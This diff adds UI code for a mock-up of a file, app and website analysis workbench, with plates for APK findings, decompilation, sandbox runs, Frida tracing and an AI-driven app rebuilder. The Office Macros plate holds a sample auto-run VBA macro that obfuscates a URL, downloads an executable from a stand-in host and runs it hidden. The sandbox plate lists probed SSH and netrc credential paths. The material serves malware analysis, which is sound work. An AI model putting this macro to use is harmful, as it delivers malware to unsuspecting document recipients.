+const TITLES = {overview:'Overview',dex:'DEX & Smali',security:'Security','p-overview':'Overview',code:'Code view',brief:'Build Brief',sandbox:'Run in sandbox','w-pages':'Pages','o-macros':'Macros'};
+const T = id => TITLES[id] || (P[id] ? P[id][0] : id);
+
+const TOOLS = [
+  ['Intake',[['open','Open anything','⊕'],['recent','Cases','▤']]],
+  ['Live',[['phone','Android phone','▯'],['frida','Frida trace','ƒ'],['sandbox-g','Linux sandbox','▣'],['website','Visit website','⌁']]],
+  ['Workbench',[['compare','Compare versions','⇄'],['builder','Builder','⚒'],['check','Check a build','✓'],['assets','Pictures & 3D','◩']]],
+  ['System',[['agent','Agent & MCP','⌘'],['settings','Tools & keys','⚙'],['recognised','Recognised only','…'],['index','Feature index','#']]],
+];
+
+/* ===================== HELPERS ===================== */
+let cur = 'apk', lens = 'open', evN = 0;
+const $ = s => document.querySelector(s);
+const head = (no,title,intro,acts='') => `<div class="plate-head"><div><div class="no">PLATE ${no}</div><h1>${title}</h1>${intro?`<p>${intro}</p>`:''}</div><div class="acts">${acts}</div></div>`;
+const pin = id => `<button class="pin" data-pin="${id}" title="Add to notebook">E-${id} ＋</button>`;
+const sevRow = (r,cols) => { const s='HMLI'.includes(r[0])&&r[0].length===1; return `<tr class="sev ${s?r[0]:''}">${(s?[`<span class="sevl">${r[0]}</span>`,...r.slice(1)]:r).map((c,i)=>`<td class="${i===0||/^[0-9.]/.test(c)?'m':''}">${c}</td>`).join('')}<td>${pin((++evN*137).toString(16).toUpperCase().slice(-4))}</td></tr>`;};
+const table = (cols,rows) => `<table><tr>${cols.map(c=>`<th>${c}</th>`).join('')}<th></th></tr>${rows.map(r=>sevRow(r,cols)).join('')}</table>`;
+
+/* ===================== PLATES ===================== */
+const R = {
+open:()=> head('00','Open <em>anything</em>','A file, a folder, a website address or a phone. File Lens reads it and says what it is — nothing runs and nothing is uploaded unless you switch to Live.',
+  `<button class="btn">Open file</button><button class="btn">Open folder</button>`)+
+ `<div class="intake"><div class="sheet drop"><div class="reticle"></div><div class="big">Drop it here</div>
+  <div class="mono dim">APK · AAB · EXE · DLL · ELF · JAR · DEX · .NET · asar · Office · PDF · WASM · LNK · MSI · deb · rpm · ISO · 60+ kinds</div>
+  <div class="mono faint">hashed as a stream · only the head and the index are read</div></div>
+  <div><div class="sheet"><h3>Website</h3><div class="field"><span>https://</span><input placeholder="address to inspect"></div>
+   <p class="dim" style="margin-top:8px">First look is a single request. Full inspection visits pages in a hidden, sandboxed browser with a throw-away session.</p>
+   <div class="acts" style="margin-top:10px"><button class="btn">First look</button><button class="btn go">Full inspection</button></div></div>
+  <div class="sheet"><h3>Phone <span class="verd">● connected</span></h3><dl class="facts"><dt>Device</dt><dd>Galaxy S10 · Android 12</dd><dt>Patch</dt><dd class="amber">14 months old</dd><dt>Root</dt><dd>no · verified boot green</dd></dl>
+   <div class="acts" style="margin-top:10px"><button class="btn" data-go="phone">Installed apps</button></div></div></div></div>
+ <div class="sheet recent"><h3>Recent cases <span>notebook saved per target</span></h3>${table(['Target','Kind','Findings','Opened'],[['Cantina 6.40.0.apk','Android app','31 · 3 high','today'],['putty.exe','Windows program','9','today'],['https://example-shop.com','Website','17 · 2 high','yesterday'],['Invoice_0412.docm','Word + macros','6 · 4 high','28 Nov']])}</div>`,
+
+overview:()=> head('01','Cantina <em>6.40.0</em>','The whole app on one sheet. Every number links to the plate it came from.',`<button class="btn" data-go="compare">Compare with another version</button><button class="btn" data-go="brief">Build Brief</button>`)+
+ `<div class="cols c4">${[['Permissions','23','7 dangerous'],['Components','148','12 exported'],['Classes','41,208','3 DEX files'],['Native','9','arm64 · armv7']].map(([a,b,c])=>`<div class="sheet"><h3>${a}</h3><div class="big">${b}</div><div class="mono dim">${c}</div></div>`).join('')}</div>
+ <div class="cols c21"><div class="sheet"><h3>Risk reading <span>static only — what the code can do, not a verdict</span></h3>
+  <div class="gauge"><div class="needle" style="left:58%" data-v="58"></div></div><div class="gscale"><span>0 quiet</span><span>25</span><span>50</span><span>75</span><span>100 loud</span></div>
+  <dl class="facts" style="margin-top:14px"><dt>High</dt><dd class="oxide">3 — contacts read at startup · cleartext CDN · exported receiver</dd><dt>Medium</dt><dd class="amber">9</dd><dt>Library only</dt><dd class="dim">14 (Firebase, AppsFlyer, Branch)</dd><dt>Obfuscation</dt><dd>38% single-letter names</dd></dl></div>
+ <div class="sheet"><h3>Identity</h3><dl class="facts"><dt>Package</dt><dd>com.cantina.app</dd><dt>SDK</dt><dd>26 → 35</dd><dt>Signer</dt><dd>Cantina Inc.</dd><dt>Schemes</dt><dd>v2 + v3</dd><dt>Size</dt><dd>47.9 MB</dd></dl></div></div>`,
+
+security:()=> head('02','Security','Findings backed by exact call sites. Calls that live only inside bundled libraries are shown as info, not blamed on the app.',`<button class="btn">Group by SDK</button><button class="btn">Go deeper ▸</button>`)+
+ `<div class="sheet"><h3>Findings <span>31 · score 58</span></h3>${table(['','Finding','Called from','DEX · offset'],[['H','Reads contacts','com.cantina.contacts.Sync.run()','classes2 · 0x3a91c'],['H','Cleartext traffic allowed','network_security_config','res/xml'],['H','Exported receiver, no permission','.share.ShareReceiver','manifest'],['M','Loads code at run time','com.cantina.plugins.Loader.load()','classes3 · 0x10f40'],['M','Hard-coded key (Firebase)','AIzaSy•••••••••••••••','resources'],['L','WebView JavaScript bridge','.web.HelpActivity','classes · 0x8a2e0'],['I','Device ID read','AppsFlyer (library)','classes2 · 0x77c10']])}</div>`,
+
+dex:()=> head('03','DEX & <em>Smali</em>','Every class, every method. Smali on demand, Java through JADX, and “who calls this”.',`<button class="btn">Java (JADX)</button><button class="btn">Apply mapping.txt</button>`)+
+ `<div class="split"><div class="list">${['Sync','SyncWorker','ContactsRepo','Loader','ShareReceiver','HelpActivity','a.a.b','a.a.c','b.x'].map((c,i)=>`<a class="${i==0?'on':''}">com.cantina.…${c}<span class="faint">${[12,4,9,3,2,6,40,18,7][i]}</span></a>`).join('')}</div>
+ <div><pre class="code" style="border:0;max-height:none"><span class="c"># com.cantina.contacts.Sync.run()V   classes2.dex @0x3a91c</span>
+<span class="k">.method public</span> run()V
+    <span class="k">.registers</span> 6
+    <span class="a">iget-object</span> v0, p0, Lcom/cantina/contacts/Sync;->ctx:Landroid/content/Context;
+    <span class="a">invoke-virtual</span> {v0}, Landroid/content/Context;->getContentResolver()Landroid/content/ContentResolver;
+    <span class="a">move-result-object</span> v1
+    <span class="a">sget-object</span> v2, <span class="x">Landroid/provider/ContactsContract$Contacts;->CONTENT_URI</span>
+    <span class="a">invoke-virtual/range</span> {v1 .. v5}, Landroid/content/ContentResolver;->query(…)
+    <span class="a">const-string</span> v3, <span class="s">"https://api.cantina.com/v3/contacts/match"</span>
+    <span class="a">invoke-static</span> {v3, v1}, Lcom/cantina/net/Api;->post(Ljava/lang/String;Landroid/database/Cursor;)V
+    <span class="k">return-void</span>
+<span class="k">.end method</span></pre></div>
+ <div class="tree"><div class="faint">WHO CALLS THIS</div><b>Sync.run()</b><br>├ SyncWorker.doWork()<br>│ └ WorkManager (library)<br>└ MainActivity.onResume()<br><br><div class="faint">STRINGS USED</div>api.cantina.com/v3/contacts/match<br><br><div class="faint">EVIDENCE</div>${pin('3A91')}</div></div>`,
+
+brief:()=> head('04','Build <em>Brief</em>','What a builder needs to make an original app with comparable features — each line says where File Lens found it. No code, logos, artwork or brand are carried over.',`<button class="btn">Markdown</button><button class="btn">JSON</button><button class="btn go" data-go="builder">Build a comparable app</button>`)+
+ `<div class="cols c2"><div class="sheet"><h3>Screens</h3>${table(['','Screen','Found in'],[['I','Splash → onboarding','launcher activity'],['I','Feed','layout activity_main'],['I','Contact match','Sync + layouts'],['I','Deep link cantina://','intent filter']])}</div>
+ <div class="sheet"><h3>Capabilities & services</h3>${table(['','Need','Because'],[['I','Contacts access','READ_CONTACTS + call site'],['I','Push messages','Firebase SDK'],['I','Back end','api.cantina.com (3 paths)'],['I','Encrypted local DB','libsqlcipher.so']])}</div></div>
+ <div class="sheet"><h3>Can\u2019t be seen statically</h3><p class="dim">Server logic · what the feed algorithm ranks by · content behind sign-in.</p></div>`,
+
+'p-overview':()=> head('01',`${TARGETS[cur].name}`,'Version info, icon, manifest, what it was built with and which installer or packer wrapped it.',`<button class="btn" data-go="compare">Compare versions</button>`)+
+ `<div class="cols c3"><div class="sheet"><h3>Identity</h3><dl class="facts"><dt>Product</dt><dd>PuTTY 0.85</dd><dt>Company</dt><dd>Simon Tatham</dd><dt>Arch</dt><dd>x64 · GUI</dd><dt>Asks for admin</dt><dd>no</dd></dl></div>
+ <div class="sheet"><h3>Built with</h3><dl class="facts"><dt>Compiler</dt><dd>MSVC 19.3</dd><dt>Installer</dt><dd>—</dd><dt>Packer</dt><dd>none</dd><dt>Overlay</dt><dd>signature only</dd></dl></div>
+ <div class="sheet"><h3>Signature</h3><div class="big verd">Intact</div><div class="mono dim">unchanged since signing · signer verifies</div></div></div>
+ <div class="sheet"><h3>Abilities <span>capabilities, not verdicts</span></h3>${table(['','Ability','Because'],[['L','Network','ws2_32 connect, getaddrinfo'],['I','Clipboard','OpenClipboard'],['I','Registry','RegOpenKeyExW']])}</div>`,
+
+code:()=> head('05','Code <em>view</em>','Functions, disassembly, cross-references and a call tree from rizin. C-like code from Ghidra, saved per file so the slow first run is paid once.',`<button class="btn">Disassembly</button><button class="btn go">Ghidra C</button><button class="btn">Decompile all</button>`)+
+ `<div class="split"><div class="list">${['main','sub_401a20','ssh2_kex','ssh_connect','term_init','sym.imp.connect','sym.imp.CreateFileW'].map((f,i)=>`<a class="${i==1?'on':''}">${f}<span class="faint">0x40${(1000+i*733).toString(16)}</span></a>`).join('')}</div>
+ <div><pre class="code" style="border:0;max-height:none"><span class="c">/* Ghidra · sub_401a20 · cached 01 Dec */</span>
+<span class="k">int</span> sub_401a20(<span class="k">char</span> *host, <span class="k">int</span> port)
+{
+  <span class="k">struct</span> addrinfo *res;
+  <span class="k">if</span> (getaddrinfo(host, <span class="a">NULL</span>, &hints, &res) != 0) {
+    log_error(<span class="s">"Host does not exist"</span>);
+    <span class="k">return</span> -1;
+  }
+  sock = <span class="x">connect</span>(s, res->ai_addr, res->ai_addrlen);
+  <span class="k">return</span> sock;
+}</pre></div>
+ <div class="tree"><div class="faint">CALL TREE</div><b>main</b><br>└ ssh_connect<br>&nbsp;&nbsp;└ <b class="amber">sub_401a20</b><br>&nbsp;&nbsp;&nbsp;&nbsp;├ getaddrinfo<br>&nbsp;&nbsp;&nbsp;&nbsp;└ connect<br><br><div class="faint">XREFS TO</div>ssh_connect +0x44<br>proxy_open +0x1c<br><br>${pin('1A20')}</div></div>`,
+
+sandbox:()=> head('06','Run in <em>sandbox</em>','The program runs inside bubblewrap under strace: system read-only, your home and drives hidden, no network unless you allow it, stopped at the time limit.')+
+ `<div class="gate"><b>THIS RUNS THE PROGRAM</b><label><input type="checkbox"> I understand</label><label><input type="checkbox"> allow network</label><label>limit <input value="30" size="3" class="mono" style="background:var(--bg2);border:1px solid var(--line);padding:2px 4px"> s</label><button class="btn warn">Run</button></div>
+ <div class="cols c2"><div class="sheet"><h3>What it did</h3>${table(['','Action','Detail'],[['M','Wrote','~/.config/gh/hosts.yml (inside sandbox)'],['L','Network','DNS api.github.com — blocked'],['I','Started','git --version'],['I','Exit code','1']])}</div>
+ <div class="sheet"><h3>Files looked for, not found</h3><pre class="code">~/.ssh/id_ed25519\n/etc/gh/config.yml\n~/.netrc</pre></div></div>`,
+
+'w-pages':()=> head('01','Pages','Desktop and phone screenshots, structure, navigation and forms for each page visited.',`<button class="btn" data-go="brief">Website Build Brief</button>`)+
+ `<div class="sheet"><h3>Captured <span>14 pages · depth 2 · same host</span></h3><div class="film">${['/','/shop','/product/42','/cart','/account','/contact','/about'].map(p=>`<div class="frame"><div class="scr"></div><p>${p}</p></div>`).join('')}</div></div>
+ <div class="cols c2"><div class="sheet"><h3>Navigation</h3><pre class="code">Home · Shop · Sale · About · Contact · Account</pre></div><div class="sheet"><h3>Colours & fonts</h3><div style="display:flex;gap:6px">${['#1d2b36','#f7f3ea','#e9573f','#2f7d6d','#c9b98f'].map(c=>`<div style="width:44px;height:44px;background:${c};border:1px solid var(--line2)"></div>`).join('')}</div><p class="mono dim" style="margin-top:8px">Inter · Playfair Display</p></div></div>`,
+
+'o-macros':()=> head('01','Macros','Every VBA module with full source. Lines that run automatically, start programs, download, write files or call Windows are marked in place.')+
+ `<div class="split" style="grid-template-columns:200px 1fr 240px"><div class="list"><a class="on">ThisDocument<span class="faint">auto</span></a><a>Module1<span class="faint">34</span></a><a>Helpers<span class="faint">12</span></a></div>
+ <div><pre class="code" style="border:0;max-height:none"><span class="k">Private Sub</span> <span class="x">Document_Open()</span>   <span class="c">' ← runs automatically</span>
+    <span class="k">Dim</span> u <span class="k">As String</span>
+    u = Chr(104) & Chr(116) & Chr(116) & Chr(112) <span class="c">' ← obfuscated: "http"</span>
+    u = u & <span class="s">"://files.example.net/p.bin"</span>
+    <span class="x">URLDownloadToFile</span> 0, u, Environ(<span class="s">"TEMP"</span>) & <span class="s">"\\p.exe"</span>, 0, 0
+    <span class="x">Shell</span> Environ(<span class="s">"TEMP"</span>) & <span class="s">"\\p.exe"</span>, vbHide
+<span class="k">End Sub</span></pre></div>
+ <div class="tree"><div class="faint">MARKED</div><span class="oxide">auto-run</span> Document_Open<br><span class="oxide">download</span> URLDownloadToFile<br><span class="oxide">runs program</span> Shell<br><span class="amber">obfuscation</span> Chr() chain<br><br><div class="faint">MENTIONS</div>files.example.net<br>p.exe</div></div>`,
+
+phone:()=> head('L1','Android <em>phone</em>','Connected over USB, no root needed. List apps, copy one off and inspect it, or run it and watch.',`<button class="btn">Install APK…</button>`)+
+ `<div class="cols c12"><div class="sheet"><h3>Galaxy S10</h3><dl class="facts"><dt>Android</dt><dd>12 · One UI 4.1</dd><dt>Patch</dt><dd class="amber">2025-10 (14 mo)</dd><dt>Root</dt><dd>no</dd><dt>Boot</dt><dd>verified · green</dd><dt>Apps</dt><dd>212 user · 380 system</dd></dl></div>
+ <div class="sheet"><h3>Installed apps <span>user · system</span></h3>${table(['','App','Version','Installer','Flags'],[['I','com.cantina.app','6.40.0','Play Store','—'],['M','com.cleaner.boost','2.1','sideloaded','debuggable'],['I','org.fdroid.fdroid','1.20','F-Droid','—']])}<div class="acts" style="margin-top:10px"><button class="btn">Copy to this computer & inspect</button><button class="btn" data-go="frida">Make traceable copy</button><button class="btn warn">Remove</button></div></div></div>
+ <div class="gate"><b>RUN AND WATCH</b><span class="dim">Starts the app on the phone and records what it does.</span><label><input type="checkbox"> I understand</label><label><input type="checkbox"> random taps</label><label><input type="checkbox"> trace with Frida</label><button class="btn warn">Start</button></div>
+ <div class="sheet"><h3>Last run · com.cantina.app · 2 min</h3><div class="film">${['Splash','Sign in','Contacts permission','Feed','Profile','Settings'].map(p=>`<div class="frame"><div class="scr"></div><p>${p}</p></div>`).join('')}</div>
+ <div class="lanes" style="margin-top:14px">${[['Network','',[4,9,12,30,31,55,70]],['Files','v',[6,40]],['Personal data','o',[22,23]],['Crypto','s',[8,60]],['Crashes','o',[]]].map(([n,c,xs])=>`<div class="lane"><span>${n}</span><div>${xs.map(x=>`<i class="${c}" style="left:${x}%"></i>`).join('')}</div></div>`).join('')}</div></div>`,
+
+frida:()=> head('L2','Frida <em>trace</em>','Without root: File Lens makes a traceable copy, starts it paused, loads the trace and resumes — so startup is caught too. Put the original back when you\u2019re done.',`<button class="btn">Make traceable copy</button><button class="btn warn">Install (replaces app)</button><button class="btn">Put the original back</button>`)+
+ `<div class="sheet"><h3>Copy status</h3><dl class="facts"><dt>Startup class</dt><dd>com.cantina.App (classes.dex rebuilt · 45 s)</dd><dt>Signed with</dt><dd>File Lens key</dd><dt>Original</dt><dd>kept · 3 APK parts</dd></dl></div>
+ <div class="sheet"><h3>Trace <span>each counted, with where in the app it came from</span></h3>${table(['','Event','Detail','From'],[['H','Contacts query','ContactsContract.Contacts · 1,204 rows','contacts.Sync.run'],['M','HTTP POST','api.cantina.com/v3/contacts/match','net.Api.post'],['M','AES/GCM','key 32 B · iv 12 B','crypto.Box.seal'],['L','Android ID','read ×3','AppsFlyer'],['I','dex loaded','plugins/feed.jar','plugins.Loader']])}</div>`,
+
+compare:()=> head('W1','Compare <em>versions</em>','Pick an older and a newer copy. Changes become evidence.',`<button class="btn">Choose other version…</button>`)+
+ `<div class="sheet"><h3>Cantina 6.39.2 → 6.40.0</h3><table class="diff"><tr><th></th><th>Part</th><th>Change</th><th></th></tr>${[['add','+','Permission','READ_CONTACTS'],['add','+','Component','.share.ShareReceiver (exported)'],['chg','~','Fact','targetSdk 34 → 35'],['rem','−','Host','legacy.cantina.net'],['add','+','Finding','Reads contacts (high)'],['chg','~','Signer','unchanged']].map(([c,m,a,b])=>`<tr class="${c}"><td class="m">${m}</td><td class="m">${a}</td><td>${b}</td><td>${pin('C'+Math.floor(Math.random()*900+100))}</td></tr>`).join('')}</table></div>`,
+
+builder:()=> head('W2','Builder','Claude Code builds an original comparable app from the brief, inside its own folder only — new name, no copied code or brand.',`<button class="btn go">Start</button><button class="btn">Stop</button>`)+
+ `<div class="cols c12"><div class="sheet"><h3>Job</h3><dl class="facts"><dt>New name</dt><dd>Circlely</dd><dt>Folder</dt><dd>~/builds/circlely</dd><dt>Spend cap</dt><dd>$12.00</dd><dt>Assets</dt><dd>fal.ai · $4 limit</dd></dl><div style="margin-top:12px" class="mono dim">spent $3.40</div><div class="bar"><b style="width:28%"></b></div></div>
+ <div class="sheet"><h3>Live activity <span>build-activity.log</span></h3><div class="log"><b>14:31</b> read BRIEF.md (screens 6 · capabilities 4)<br><b>14:31</b> write app/package.json<br><b>14:32</b> write app/src/screens/Onboarding.tsx<br><b>14:33</b> generate_image "friendly people-matching illustration" → app/public/hero.png ($0.04)<br><b>14:34</b> npm install (allowed)<br><b>14:36</b> write FEATURES.md — 9 built · 2 stand-in · 1 not built<br><b>14:36</b> done</div></div></div>`,
+
+check:()=> head('W3','Check a <em>build</em>','Installs and builds the result, screenshots every screen, and lays it beside the original.',`<button class="btn go">Run check</button>`)+
+ `<div class="sheet"><h3>Side by side <span>CHECK.json</span></h3><div class="cols c3">${['Onboarding','Feed','Contact match'].map(s=>`<div><div class="pair"><div class="shot"></div><div class="shot b"></div></div><div class="cap"><span>original</span><span>${s}</span><span>rebuild</span></div></div>`).join('')}</div></div>
+ <div class="sheet"><h3>FEATURES.md</h3>${table(['','Feature','State'],[['I','Onboarding','built'],['I','Feed','built'],['M','Contact match','stand-in (local sample data)'],['H','Payments','not built']])}</div>`,
+
+assets:()=> head('W4','Pictures & <em>3D</em>','Your own provider key, stored encrypted by the system keychain. Writes only inside the build\u2019s app folder and refuses descriptions that name the original.')+
+ `<div class="cols c3">${[['fal.ai','Nano Banana Pro · Tripo h3.1','set'],['OpenAI','gpt-image-2','not set'],['Meshy','text / image → GLB','not set']].map(([a,b,c])=>`<div class="sheet"><h3>${a} <span class="${c=='set'?'verd':'faint'}">${c}</span></h3><div class="mono dim">${b}</div><div class="acts" style="margin-top:10px"><button class="btn">${c=='set'?'Replace key':'Add key'}</button></div></div>`).join('')}</div>
+ <div class="sheet"><h3>Budget <span>.filelens-assets/budget.json</span></h3><div class="bar"><b style="width:35%"></b></div><p class="mono dim" style="margin-top:6px">$1.40 of $4.00 · 22 images · 1 model</p></div>`,
+
+website:()=>R['w-pages'](),
+'sandbox-g':()=>R.sandbox(),
+recent:()=>R.open(),
+
+agent:()=> head('S1','Agent & <em>MCP</em>','Everything on these plates is also a command and an MCP tool, so an AI agent can use File Lens directly.',`<button class="btn">Copy Claude Code setup</button>`)+
+ `<div class="sheet"><h3>Connect</h3><pre class="code">claude mcp add filelens -- "/opt/File Lens/resources/agent/filelens-agent" mcp</pre></div>
+ <div class="sheet"><h3>28 tools</h3><div class="idx" style="columns:3 200px">${'identify inspect_apk inspect_program code_overview functions imports strings disassemble who_uses decompile check_website inspect_electron_app dotnet_types dotnet_source inspect_java java_source compare run_in_sandbox inspect_pdf inspect_wasm inspect_office inspect_shortcut android_devices android_apps android_pull_app android_run_and_watch android_make_traceable android_install'.split(' ').map(t=>`<a>filelens_${t}<span>mcp</span></a>`).join('')}</div></div>`,
+
+settings:()=> head('S2','Tools & <em>keys</em>','Helpers File Lens can use. Missing ones turn their feature off with a note — nothing breaks.')+
+ `<div class="sheet">${table(['','Helper','Used for','State'],[['I','JADX','Java from DEX','bundled'],['I','rizin','code view','/usr/bin/rizin'],['I','Ghidra analyzeHeadless','C code','~/ghidra_11.2'],['I','ILSpy ilspycmd','.NET → C#','found'],['I','Java + Vineflower','Java source','found'],['L','bubblewrap + strace','Linux sandbox','found'],['M','Python frida · smali · apksigner','Frida trace','frida module missing'],['I','adb','Android phone','found']])}</div>`,
+
+recognised:()=> head('S3','Recognised <em>only</em>','File Lens names these and records their hash. A full inspector for each is planned — shown here so nothing is hidden.')+
+ `<div class="sheet"><div class="idx">${['Android App Bundle (AAB)','VS Code extension (VSIX)','NuGet package','ZIP listing','Linux core dump','Standalone DEX','Compiled Python (.pyc)','gzip · tar · 7z · RAR · xz · bzip2 · zstd','SQLite database (tables & SQLCipher)','Network capture (pcap)','MSI · cab installers','deb · rpm packages','ISO & disk images','Unity game folder','.NET app folder','Web / Node project'].map(x=>`<a>${x}<span class="tag plan">planned</span></a>`).join('')}</div></div>`,
+
+index:()=> head('##','Feature <em>index</em>','Every feature and where it lives. Click to jump.')+
+ `<div class="idx">${INDEX.map(([g,items])=>`<section><h4>${g}</h4>${items.map(([n,t,l,plan])=>`<a data-target="${t||''}" data-go="${l}">${n}<span>${plan?'<span class="tag plan">planned</span>':(t?TARGETS[t].name.split(/[ /]/).pop().slice(0,14):'tool')}</span></a>`).join('')}</section>`).join('')}</div>`,
+};
+
+const INDEX = [
+ ['Intake',[['Open file / folder / drop','','open'],['Website address','','open'],['Identify 60+ kinds','','open'],['Cases & per-target notebook','','recent'],['Evidence numbers','','open'],['Report export (MD · JSON · HTML)','','open']]],
+ ['Android app',[['Overview & risk reading','apk','overview'],['Manifest','apk','manifest'],['Permissions by tier','apk','permissions'],['Components & exported audit','apk','components'],['Resources (arsc)','apk','resources'],['Files & previews','apk','files'],['DEX, Smali, JADX, who-calls','apk','dex'],['Native libraries','apk','native'],['Signing certificates','apk','certs'],['Network trust','apk','nettrust'],['Security findings + SDKs','apk','security'],['Size report','apk','size'],['Build Brief','apk','brief'],['ProGuard mapping · Kotlin names','apk','dex',1]]],
+ ['Programs',[['Windows overview & installers','exe','p-overview'],['Authenticode','exe','signature'],['Protections','exe','protections'],['Sections & entropy','exe','sections'],['Imports / exports','exe','imports'],['Interface text','exe','interface'],['Strings & indicators','exe','strings'],['Code view · rizin · Ghidra','exe','code'],['Linux ELF','elf','p-overview'],['Linux sandbox run','elf','sandbox'],['Trusted-root & revocation check','exe','signature',1]]],
+ ['Websites',[['Pages & screenshots','web','w-pages'],['Requests','web','w-requests'],['Scripts & secrets','web','w-scripts'],['Cookies & trackers','web','w-cookies'],['Security headers','web','w-headers'],['Forms','web','w-forms'],['Website Build Brief','web','brief']]],
+ ['Documents & code',[['Office macros','doc','o-macros'],['Excel 4 macros','doc','o-xlm'],['DDE & links','doc','o-dde'],['Embedded objects','doc','o-embedded'],['PDF actions','pdf','pdf-actions'],['PDF attachments','pdf','pdf-attach'],['Java classes','jar','j-classes'],['.NET types & C#','net','n-types'],['Electron app','ele','e-fuses'],['WebAssembly','wasm','wa-imports'],['Windows shortcut','lnk','lnk']]],
+ ['Live & build',[['Android phone','','phone'],['Run and watch','','phone'],['Frida trace','','frida'],['Compare versions','','compare'],['Builder','','builder'],['Check a build','','check'],['Pictures & 3D','','assets'],['Agent & MCP','','agent'],['Tools & keys','','settings']]],
+ ['Planned',[['VirusTotal lookup','','settings',1],['Custom rules (YARA-style)','','settings',1],['mitmproxy · live logcat','','phone',1],['apktool · aapt2 · keystore compare','','settings',1],['Report history across versions','','compare',1],['Plug-ins','','settings',1],['Recognised-only types','','recognised']]],
+];
+
+/* ===================== RENDER ===================== */
+function rail(){
+  const t = TARGETS[cur];
+  let h = `<h6>Case · ${ICON[cur]} <span>${t.lenses.length} plates</span></h6>`;
+  h += t.lenses.map((l,i)=>`<a data-go="${l}" class="${l===lens?'on':''}"><i>${String(i+1).padStart(2,'0')}</i>${T(l)}${l==='security'?'<small class="h">3H</small>':''}</a>`).join('');
+  TOOLS.forEach(([g,items])=>{h+=`<h6>${g}</h6>`+items.map(([id,n,ic])=>`<a data-go="${id}" class="${id===lens?'on':''}"><i>${ic}</i>${n}</a>`).join('')});
+  $('#rail').innerHTML = h;
+}
+function plate(){
+  evN = 0;
+  const f = R[lens];
+  if (f) $('#plate').innerHTML = f();
+  else { const [t,intro,cols,rows] = P[lens]; $('#plate').innerHTML = head(String(TARGETS[cur].lenses.indexOf(lens)+1).padStart(2,'0'),t,intro,`<button class="btn">Add all to evidence</button>`)+`<div class="sheet">${table(cols,rows)}</div>`; }
+  $('#plate').scrollTop = 0;
+}
+function header(){
+  const t = TARGETS[cur];
+  $('#tName').textContent = t.name; $('#tKind').textContent = t.kind; $('#tSha').textContent = t.sha; $('#tEv').textContent = t.ev + ' records';
+}
+function go(l,target){
+  if (target && TARGETS[target]) { cur = target; $('#targetSel').value = target; header(); }
+  lens = l; rail(); plate();
+}
+/* ledger */
+const notes = [];
+function ledger(tab){
+  document.querySelectorAll('.ltabs button').forEach(b=>b.classList.toggle('on',b.dataset.l===tab));
+  const L = $('#lbody');
+  if (tab==='ev') L.innerHTML = [['3A91','Contacts read at startup','dex · classes2 @0x3a91c'],['0F40','Code loaded at run time','dex · classes3 @0x10f40'],['77C1','Android ID read','AppsFlyer (library)'],['1A04','package com.cantina.app','manifest'],['A0C2','Cleartext *.cdn-legacy','network_security_config']].map(([i,t,w])=>`<div class="entry"><div class="ev"><span>E-${i}</span><span>${w}</span></div><p>${t}</p></div>`).join('');
+  if (tab==='nb') L.innerHTML = `<div class="note"><small>BRIEF</small>Does Cantina upload the whole address book, or only hashes?</div>${notes.map(n=>`<div class="note"><small>FINDING · ${n}</small>Pinned from plate</div>`).join('')}<div class="note"><small>FINDING · E-3A91 E-0F40</small>Contacts are read in Sync.run() and posted to /v3/contacts/match.</div><div class="note q"><small>OPEN QUESTION</small>Are contacts hashed before upload? → check with Frida trace (crypto lane).</div><textarea placeholder="write a note…" style="width:100%;margin-top:8px;background:var(--bg2);border:1px solid var(--line);padding:8px;min-height:70px"></textarea>`;
+  if (tab==='act') L.innerHTML = `<div class="log" style="height:auto;border:0;padding:0">${['14:22 opened Cantina 6.40.0.apk','14:22 3 DEX · 41,208 classes','14:23 security · 31 findings','14:25 JADX Sync.java','14:31 builder started','14:36 builder done · FEATURES.md'].map(x=>`<b>${x.slice(0,5)}</b> ${x.slice(6)}<br>`).join('')}</div>`;
+}
+/* command palette */
+const CMDS = [['identify <path>','what is it','open'],['apk <file>','Android app','overview'],['program <file>','Windows / Linux program','p-overview'],['code · functions','code view','code'],['uses <name>','who calls / uses it','dex'],['decompile <addr>','Ghidra C','code'],['website <url>','inspect a website','w-pages'],['compare <old> <new>','compare versions','compare'],['run <prog> --yes-run-it','Linux sandbox','sandbox'],['phones · phone-apps','Android phone','phone'],['phone-run --trace','Frida trace','frida'],['office · pdf · lnk · wasm','documents','o-macros'],['gen-image · gen-budget','pictures & 3D','assets'],['mcp','serve MCP tools','agent']];
+function palette(q=''){
+  const P = $('#palette'); const m = CMDS.filter(c=>(c[0]+c[1]).includes(q.replace(/^\//,'')));
+  P.innerHTML = m.map((c,i)=>`<a data-go="${c[2]}" class="${i?'':'sel'}"><b>${c[0]}</b><span>${c[1]}</span></a>`).join('');
+  P.classList.toggle('open', m.length>0);
+}
+/* events */
+document.addEventListener('click',e=>{
+  const g = e.target.closest('[data-go]');
+  if (g){ const l = g.dataset.go; let tg = g.dataset.target || null;
+    if (!tg && !TARGETS[cur].lenses.includes(l) && !R[l]) tg = Object.keys(TARGETS).find(k=>TARGETS[k].lenses.includes(l));
+    go(l, tg);
+    $('#palette').classList.remove('open'); return; }
+  const p = e.target.closest('[data-pin]');
+  if (p){ notes.push('E-'+p.dataset.pin); p.textContent='pinned ✓'; p.style.color='var(--amber)'; if(document.querySelector('.ltabs .on').dataset.l==='nb') ledger('nb'); return; }
+  const lt = e.target.closest('.ltabs button'); if (lt) ledger(lt.dataset.l);
+  const md = e.target.closest('[data-mode]');
+  if (md){ document.querySelectorAll('[data-mode]').forEach(b=>b.classList.toggle('on',b===md));
+    go({static:TARGETS[cur].lenses[0],live:'phone',build:'brief'}[md.dataset.mode]); }
+});
+$('#themeBtn').onclick = ()=>{ const r=document.documentElement; const d=r.dataset.theme==='dark'; r.dataset.theme=d?'light':'dark'; $('#themeBtn').textContent=d?'◐ Darkroom':'◐ Daylight'; };
+$('#targetSel').innerHTML = Object.entries(TARGETS).map(([k,v])=>`<option value="${k}">${ICON[k]}  ${v.name}</option>`).join('');
+$('#targetSel').onchange = e=>{ cur=e.target.value; header(); go(TARGETS[cur].lenses[0]); };
+const ci = $('#cmdIn');
+ci.addEventListener('input',()=>palette(ci.value));
+ci.addEventListener('keydown',e=>{ if(e.key==='Enter'){ const s=$('#palette .sel'); if(s) s.click(); ci.value=''; } if(e.key==='Escape'){ $('#palette').classList.remove('open'); ci.blur(); }});
+document.addEventListener('keydown',e=>{ if(e.key==='/' && document.activeElement!==ci && !/INPUT|TEXTAREA/.test(document.activeElement.tagName)){ e.preventDefault(); ci.focus(); palette(''); }
+  if((e.ctrlKey||e.metaKey)&&e.key==='k'){ e.preventDefault(); ci.focus(); palette(''); }});
